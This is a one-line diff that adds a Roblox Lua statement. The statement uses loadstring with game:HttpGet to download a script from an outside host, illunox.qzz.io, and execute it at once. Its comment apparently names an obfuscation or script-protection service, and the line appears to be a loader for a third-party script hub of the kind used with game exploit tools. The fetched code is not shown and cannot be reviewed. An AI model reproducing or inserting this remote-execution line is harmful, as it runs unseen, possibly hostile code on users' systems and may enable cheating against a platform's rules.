@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://illunox.qzz.io/api/scripts/6e68a22e27a0425fa072475cbbe0878a"))() -- Protected by Illunox
